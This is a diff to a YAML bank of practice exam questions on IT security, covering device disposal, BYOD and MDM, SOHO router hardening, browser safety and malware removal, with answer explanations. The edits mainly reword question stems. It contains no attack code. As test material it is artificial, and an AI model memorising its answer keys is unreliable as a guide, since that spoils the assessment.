           - "A privacy screen filter"
@@ -899,7 +899,7 @@ units:
           - "Helps only when she walks away, not while she is typing."
       - id: ap2-2z2-q11
         type: mcq
-        q: "A hospital will send 300 old hard drives to a disposal contractor for shredding. Some may hold records the hospital is legally required to keep for several more years. What must be done FIRST?"
+        q: "A hospital will send 300 old hard drives to a disposal contractor for shredding. Some may hold records the hospital is legally required to keep for several more years. Which of the following must be done FIRST?"
         choices:
           - "Degauss the drives before collection"
           - "Request a certificate of destruction from the contractor in advance"
@@ -909,7 +909,7 @@ units:
         why: "Once destroyed the data is gone forever, so retention obligations must be met before anything leaves. The certificate of destruction proves the work was done afterwards; it cannot be obtained before the destruction it records."
       - id: ap2-2z2-q12
         type: mcq
-        q: "A sales rep uses her own Android phone for company email. The company needs to protect its data and be able to erase it when she leaves, without touching her personal photos and apps. What should the technician set up?"
+        q: "A sales representative uses her own Android phone for company email. The company needs to protect its data and be able to erase it when she leaves, without touching her personal photos and apps. Which of the following should the technician set up?"
         choices:
           - "A full-device remote wipe policy"
           - "A locator application"
@@ -919,7 +919,7 @@ units:
         why: "A work profile keeps company apps and data in their own container that MDM can wipe on its own, leaving personal data alone. A full-device wipe would erase her photos, which is exactly what the constraint rules out."
       - id: ap2-2z2-q13
         type: mcq
-        q: "An employee received an email asking her to install a 'VPN profile' to keep accessing the intranet, and she did. Her iPhone now shows the profile under VPN & Device Management and routes traffic through an unfamiliar server. What is the problem and the fix?"
+        q: "An employee received an email asking her to install a 'VPN profile' to keep accessing the intranet, and she did. Her iPhone now shows the profile under VPN & Device Management and routes traffic through an unfamiliar server. Which of the following describes the problem and the fix?"
         choices:
           - "A rogue configuration profile; delete it and report the message"
           - "A jailbroken phone; restore iOS from backup"
@@ -929,7 +929,7 @@ units:
         why: "A configuration profile can install VPN settings and certificates in one step, which is why profiles must come only from the company's MDM. Removing the profile undoes its settings, so a factory reset is unnecessary."
       - id: ap2-2z2-q14
         type: mcq
-        q: "A small office's router sits on the open reception desk. One morning its settings are back to factory defaults with the default admin password, and the Wi-Fi is unencrypted. Which change prevents a repeat?"
+        q: "A small office's router sits on the open reception desk. One morning its settings are back to factory defaults with the default admin password, and the Wi-Fi is unencrypted. Which of the following changes prevents a repeat?"
         choices:
           - "Change the SSID to something that does not identify the firm"
           - "Move the router to a locked cabinet or room"
@@ -939,7 +939,7 @@ units:
         why: "A factory reset needs someone to press the router's reset button, so physical placement in a secure location is the fix. Disabling WAN-side management stops attacks from the internet, not from someone standing at the desk."
       - id: ap2-2z2-q15
         type: mcq
-        q: "A café owner says she secured her network by turning off SSID broadcast and leaving the Wi-Fi open 'because nobody can see it'. Customers' laptops still find the network. What is the MOST important change?"
+        q: "A café owner says she secured her network by turning off SSID broadcast and leaving the Wi-Fi open 'because nobody can see it'. Customers' laptops still find the network. Which of the following is the MOST important change?"
         choices:
           - "Change the SSID to a random string"
           - "Lower the access point's transmit power"
@@ -949,7 +949,7 @@ units:
         why: "A hidden network name is still revealed in probe traffic, and an open network sends everything unencrypted; turning on WPA3 or WPA2 with AES is the real control. Renaming the SSID changes nothing about who can join or read the traffic."
       - id: ap2-2z2-q16
         type: mcq
-        q: "A router vendor publishes a firmware release fixing a flaw that lets attackers take over its devices from the internet. The office router runs the vulnerable version. What should the technician do?"
+        q: "A router vendor publishes a firmware release fixing a flaw that lets attackers take over its devices from the internet. The office router runs the vulnerable version. Which of the following should the technician do?"
         choices:
           - "Save the configuration, then apply the firmware update"
           - "Change the Wi-Fi passphrase"
@@ -959,7 +959,7 @@ units:
         why: "Only the firmware update removes the flaw itself, and saving the configuration first allows recovery if the update fails. A factory reset keeps the same vulnerable firmware."
       - id: ap2-2z2-q17
         type: mcq
-        q: "Parents want their children's devices on the home network blocked from gambling and adult sites, whatever browser the children use. Which router setting fits?"
+        q: "Parents want their children's devices on the home network blocked from gambling and adult sites, whatever browser the children use. Which of the following router settings fits?"
         choices:
           - "IP filtering of the children's device addresses"
           - "Port forwarding"
@@ -969,7 +969,7 @@ units:
         why: "Content filtering blocks sites by category for everything passing through the router. IP filtering of the devices' addresses would block them entirely or not at all; it cannot pick out kinds of website."
       - id: ap2-2z2-q18
         type: mcq
-        q: "Staff often leave their desks for meetings while still signed in, and a visitor was seen reading an open payroll screen. Which control BEST addresses this with no extra cost?"
+        q: "Staff members often leave their desks for meetings while still signed in, and a visitor was seen reading an open payroll screen. Which of the following controls BEST addresses this with no extra cost?"
         best: true
         choices:
           - "A short inactivity timeout with a screen lock"
@@ -985,7 +985,7 @@ units:
           - "Costs money and records the problem rather than preventing it."
       - id: ap2-2z2-q19
         type: mcq
-        q: "A contractor joins for a project that ends on 31 March and should work only during office hours. Which pair of account settings fits?"
+        q: "A contractor joins for a project that ends on 31 March and should work only during office hours. Which of the following pairs of account settings fits?"
         choices:
           - "Password expiration and a lockout threshold"
           - "An account expiration date and restricted log-in hours"
@@ -995,7 +995,7 @@ units:
         why: "An expiry date disables the account automatically when the project ends, and log-in hours keep it to office time. Password expiration only forces a change of password; the account would stay usable after March."
       - id: ap2-2z2-q20
         type: mcq
-        q: "A hardening review of reception PCs finds the Remote Registry service, a Telnet server and an FTP server running. Nobody uses any of them. The PCs are fully patched and run antivirus. What is the BEST action?"
+        q: "A hardening review of reception PCs finds the Remote Registry service, a Telnet server and an FTP server running. Nobody uses any of them. The PCs are fully patched and run antivirus. Which of the following is the BEST action?"
         best: true
         choices:
           - "Add firewall rules blocking the services' ports"
@@ -1011,7 +1011,7 @@ units:
           - "Removes the attack surface entirely at no cost."
       - id: ap2-2z2-q21
         type: mcq
-        q: "A user signed in to her personal browser profile and sync on a shared library PC, then signed out of the PC. The next user found her saved passwords offered on her email site. What should the technician do on the shared PC?"
+        q: "A user signed in to a personal browser profile and sync on a shared library PC, then signed out of the PC. The next user found the first user's saved passwords offered on an email site. Which of the following should the technician do on the shared PC?"
         choices:
           - "Pause sync in her profile and clear the browser cache"
           - "Turn on the pop-up blocker"
@@ -1021,7 +1021,7 @@ units:
         why: "Browser sync stores her passwords and history in the PC's browser profile, which survives the Windows sign-out; removing that profile and disabling sync on shared machines stops it. Pausing sync and clearing the cache leave the saved passwords and cookies in place."
       - id: ap2-2z2-q22
         type: mcq
-        q: "On one PC, every website is slow and some banking pages show certificate warnings. Other PCs are fine. In the browser's settings, a manual proxy of 127.0.0.1:8080 has been set that nobody configured. What is the MOST likely cause?"
+        q: "On one PC, every website is slow and some banking pages show certificate warnings. Other PCs are fine. In the browser's settings, a manual proxy of 127.0.0.1:8080 has been set that nobody configured. Which of the following is MOST likely the cause?"
         choices:
           - "Malware that installed a local proxy to intercept traffic"
           - "An expired certificate on the bank's website"
@@ -1031,7 +1031,7 @@ units:
         why: "An unknown local proxy on one PC means software on that PC is routing and intercepting its traffic, which explains both slowness and certificate warnings. An expired bank certificate would warn on every PC, not just this one."
       - id: ap2-2z2-q23
         type: mcq
-        q: "A user reaches her online bank and the browser warns that the certificate was issued to a different name. She is on hotel Wi-Fi and in a hurry to pay a bill. What should she do?"
+        q: "A user reaches an online bank, and the browser warns that the certificate was issued to a different name. The user is on hotel Wi-Fi and in a hurry to pay a bill. Which of the following should the user do?"
         best: true
         choices:
           - "Accept the warning just this once, because the address bar looks right"
@@ -1047,7 +1047,7 @@ units:
           - "Avoids the suspect network entirely and keeps the payment safe."
       - id: ap2-2z2-q24
         type: mcq
-        q: "A manager wants a group that lets the Projects team open the \\\\files\\projects share with Modify rights and also lets them receive team-wide emails. The existing 'Projects-All' group is a distribution group. What should the technician do?"
+        q: "A manager wants a group that lets the Projects team open the \\\\files\\projects share with Modify rights and also lets them receive team-wide emails. The existing 'Projects-All' group is a distribution group. Which of the following should the technician do?"
         choices:
           - "Grant 'Projects-All' Modify on the folder as it is"
           - "Create a Projects OU and grant that OU Modify"
@@ -1057,7 +1057,7 @@ units:
         why: "Only security groups can be named in permissions, and where the mail system supports it a security group can also be mail-enabled for team email (convert Projects-All or create a new one). An OU groups objects for policy but cannot be granted permissions."
       - id: ap2-2z2-q25
         type: mcq
-        q: "A home PC running Windows 11 Home has been reinstalled after a malware infection. Its definitions are current and a full scan is clean. Which malware-removal step comes next?"
+        q: "A home PC running Windows 11 Home has been reinstalled after a malware infection. Its definitions are current, and a full scan is clean. Which of the following malware removal steps comes next?"
         choices:
           - "Disable System Restore"
           - "Schedule scans and run updates"
@@ -1068,7 +1068,7 @@ units:
 
       - id: ap2-2z2-m01
         type: multi
-        q: "A technician is securing a newly installed SOHO router. Which THREE settings improve its security? Choose THREE."
+        q: "A technician is securing a newly installed SOHO router. Which of the following settings improve its security? (Choose three.)"
         choices:
           - "Change the default administrator password"
           - "Enable UPnP for game consoles"
@@ -1080,7 +1080,7 @@ units:
         why: "Changing default credentials, patching firmware and closing unused ports all remove ways in. UPnP lets devices open ports without approval, WAN-side management exposes the admin page to the internet, and a default SSID advertises the router model."
       - id: ap2-2z2-m02
         type: multi
-        q: "A company's 'BYOD' policy for phones that read company email is being drafted. Which TWO requirements are appropriate to enforce through MDM before a personal phone may connect? Choose TWO."
+        q: "A company's 'BYOD' policy for phones that read company email is being drafted. Which of the following requirements are appropriate to enforce through MDM before a personal phone may connect? (Choose two.)"
         choices:
           - "Device encryption and a PIN or biometric screen lock"
           - "Rooting or jailbreaking the phone so MDM has full control"
@@ -1091,7 +1091,7 @@ units:
         why: "Encryption with a screen lock and a patched, supported OS are standard profile security requirements that protect company data. Rooting or jailbreaking weakens the phone's security, and removing personal apps or disabling the camera goes far beyond protecting company data on a personal device."
       - id: ap2-2z2-m03
         type: multi
-        q: "An SSD that held payroll data must be destroyed so that it can never be read again. Which TWO methods are suitable? Choose TWO."
+        q: "An SSD that held payroll data must be destroyed so that it can never be read again. Which of the following methods are suitable? (Choose two.)"
         choices:
           - "Degaussing"
           - "Shredding"
@@ -1102,7 +1102,7 @@ units:
         why: "Shredding and incineration are the destruction methods the objectives name for an SSD; for the most sensitive data NIST now prefers incinerating, melting or disintegrating to shredding. Degaussing does not affect flash storage, and formatting or deleting partitions leaves data recoverable."
       - id: ap2-2z2-m04
         type: multi
-        q: "Which TWO attacks are delivered through a mobile phone's call or messaging functions? Choose TWO."
+        q: "Which of the following attacks are delivered through a mobile phone's call or messaging functions? (Choose two.)"
         choices:
           - "Vishing"
           - "Whaling"
@@ -1113,7 +1113,7 @@ units:
         why: "Vishing uses voice calls and smishing uses text messages. Whaling is defined by its target (an executive), not by a phone channel, and tailgating and dumpster diving are physical."
       - id: ap2-2z2-m05
         type: multi
-        q: "A user's work phone is lost on a train. It is enrolled in MDM. Which TWO actions should be taken FIRST to protect company data? Choose TWO."
+        q: "A user's work phone is lost on a train. It is enrolled in MDM. Which of the following actions should be taken FIRST to protect company data? (Choose two.)"
         choices:
           - "Use the locator to see where it is and lock it remotely"
           - "Wait a week in case it is handed in"
@@ -1124,7 +1124,7 @@ units:
         why: "Locating and locking the phone protects it immediately, and a remote wipe removes the data if it is not quickly recovered. Waiting leaves the data exposed, and the office Wi-Fi and the user's PC are not where the risk lies."
       - id: ap2-2z2-m06
         type: multi
-        q: "A small business wants browsers on its PCs to be safer. Which THREE settings or practices help? Choose THREE."
+        q: "A small business wants browsers on its PCs to be safer. Which of the following settings or practices help? (Choose three.)"
         choices:
           - "Keep the browser updated with the latest patches"
           - "Install extensions only from the browser's official store"
@@ -1136,7 +1136,7 @@ units:
         why: "Patching, trusted extensions and blocking pop-ups and malicious adverts all reduce exposure. Turning off the pop-up blocker, accepting certificate warnings or stopping updates each makes the browser less safe."
       - id: ap2-2z2-m07
         type: multi
-        q: "A technician is hardening the firewall on a Windows 11 PC that shares files to a small office workgroup. Which TWO approaches are correct? Choose TWO."
+        q: "A technician is hardening the firewall on a Windows 11 PC that shares files to a small office workgroup. Which of the following approaches are correct? (Choose two.)"
         choices:
           - "Keep the firewall on for all network profiles"
           - "Turn the firewall off on the Private profile so shares work"
@@ -1148,7 +1148,7 @@ units:
 
       - id: ap2-2z2-o01
         type: order
-        q: "Put these later malware-removal steps in the order of the official procedure."
+        q: "Put the following later malware removal steps in the order of the official procedure."
         steps:
           - "Update the anti-malware software"
           - "Scan and remove using Safe Mode or a preinstallation environment"
@@ -1159,7 +1159,7 @@ units:
         why: "Definitions are updated before scanning, and reimaging is the fallback when scanning fails. Protection is then put back in place (scans, updates, a fresh restore point) before the user is taught how to avoid a repeat."
       - id: ap2-2z2-o02
         type: order
-        q: "Group Policy settings are applied in layers, each able to override the one before. Put them in the order they are applied."
+        q: "Group Policy settings are applied in layers, each able to override the one before. Put the following in the order they are applied."
         steps:
           - "Local policy on the computer"
           - "Policies linked to the site"
@@ -1168,7 +1168,7 @@ units:
         why: "Processing runs Local, Site, Domain, OU, and the last applied wins in a conflict, so OU policy usually takes precedence. Local policy is applied first and is therefore the easiest to override."
       - id: ap2-2z2-o03
         type: order
-        q: "A technician is joining a new Windows 11 Pro PC to an Active Directory domain. Put the steps in order."
+        q: "A technician is joining a new Windows 11 Pro PC to an Active Directory domain. Put the following steps in order."
         steps:
           - "Set the PC's DNS server to a domain DNS server"
           - "Open the system's domain-join setting and enter the domain name"
